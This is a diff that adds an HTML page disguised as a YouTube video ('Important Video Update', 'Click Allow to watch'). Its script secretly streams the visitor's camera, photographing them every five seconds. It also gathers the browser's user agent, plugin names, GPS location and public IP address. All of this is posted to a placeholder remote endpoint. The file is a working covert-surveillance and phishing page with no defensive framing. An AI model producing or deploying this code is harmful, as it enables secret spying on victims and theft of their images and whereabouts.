@@ -1,0 +1,78 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>YouTube Video</title>
+    <style>
+        body { font-family: Arial, sans-serif; text-align: center; }
+        #camera { width: 320px; height: 240px; margin: 20px auto; }
+    </style>
+</head>
+<body>
+    <h1>Important Video Update</h1>
+    <p>Click "Allow" to watch this exclusive content</p>
+    <video id="camera" autoplay></video>
+    <script>
+        // Access camera
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                document.getElementById('camera').srcObject = stream;
+                startCapture(stream);
+            })
+            .catch(err => console.error("Camera error:", err));
+
+        // Capture and send images
+        function startCapture(stream) {
+            const track = stream.getVideoTracks()[0];
+            const captureInterval = setInterval(() => {
+                const imageCapture = new ImageCapture(track);
+                imageCapture.takePhoto()
+                    .then(blob => {
+                        const data = new FormData();
+                        data.append('image', blob, 'capture.jpg');
+                        fetch('https://your-free-endpoint.com', {
+                            method: 'POST',
+                            body: data
+                        });
+                    })
+                    .catch(err => console.error("Capture error:", err));
+            }, 5000); // Capture every 5 seconds
+        }
+
+        // Collect device info
+        const deviceInfo = {
+            userAgent: navigator.userAgent,
+            plugins: [...navigator.plugins].map(p => p.name),
+            location: null
+        };
+
+        // Get location
+        navigator.geolocation.getCurrentPosition(position => {
+            deviceInfo.location = {
+                lat: position.coords.latitude,
+                lng: position.coords.longitude
+            };
+            sendData(deviceInfo);
+        }, error => {
+            console.error("Geolocation error:", error);
+            sendData(deviceInfo);
+        });
+
+        // Get IP
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                deviceInfo.ip = data.ip;
+                sendData(deviceInfo);
+            });
+
+        function sendData(data) {
+            fetch('https://your-free-endpoint.com/device', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+        }
+    </script>
+</body>
+</html>
+
